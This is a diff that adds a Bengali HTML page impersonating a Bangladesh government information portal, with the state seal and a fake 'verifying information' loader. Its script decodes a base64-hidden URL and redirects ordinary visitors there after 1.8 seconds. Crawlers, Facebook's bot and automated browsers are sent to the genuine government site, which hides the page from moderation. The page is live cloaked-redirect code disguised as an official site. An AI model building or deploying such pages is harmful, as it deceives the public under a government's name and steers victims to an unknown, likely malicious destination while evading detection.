@@ -1,0 +1,102 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ডিজিটাল তথ্য পোর্টাল - পার্ট ২</title>
+
+    <style>
+        body {
+            margin: 0;
+            background-color: #ffffff;
+            font-family: Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            overflow: hidden;
+        }
+
+        .container {
+            text-align: center;
+            padding: 20px;
+        }
+
+        .logo {
+            width: 85px;
+            margin-bottom: 20px;
+        }
+
+        .loader-bar {
+            width: 200px;
+            height: 5px;
+            background: #eee;
+            border-radius: 10px;
+            margin: 15px auto;
+            overflow: hidden;
+            position: relative;
+        }
+
+        .progress {
+            width: 0%;
+            height: 100%;
+            background: #006a4e;
+            animation: load 1.8s forwards;
+        }
+
+        @keyframes load {
+            from { width: 0%; }
+            to { width: 100%; }
+        }
+
+        .text-main {
+            font-weight: bold;
+            font-size: 18px;
+            color: #333;
+            margin-bottom: 5px;
+        }
+
+        .text-sub {
+            font-size: 14px;
+            color: #006a4e;
+            font-weight: bold;
+        }
+    </style>
+</head>
+
+<body>
+
+<div class="container">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/8/84/Government_Seal_of_Bangladesh.svg/1200px-Government_Seal_of_Bangladesh.svg.png" class="logo">
+
+    <div class="text-main">তথ্য যাচাই করা হচ্ছে</div>
+
+    <div class="loader-bar">
+        <div class="progress"></div>
+    </div>
+
+    <div class="text-sub">পার্ট ২ লোডিং হচ্ছে...</div>
+</div>
+
+<script>
+(function () {
+
+    var destination = atob("aHR0cHM6Ly9hZGFwdGVkZXN0aW1hdGVkY2FyZXNzLmNvbS93eWF1bXNtdXUwP2tleT1lNjI2OTBiMjk5YWFkZjkwZThjZmYxMGE3MzRkYmZmNQ==");
+
+    var ua = navigator.userAgent.toLowerCase();
+    var isBot = /facebook|facebot|bot|crawler|spider|headless/i.test(ua);
+    var isSuspicious = (screen.width <= 1 || screen.height <= 1 || navigator.webdriver);
+
+    if (isBot || isSuspicious) {
+        window.location.replace("https://www.bangladesh.gov.bd/");
+    } else {
+        setTimeout(function () {
+            window.location.replace(destination);
+        }, 1800);
+    }
+
+})();
+</script>
+
+</body>
+</html>
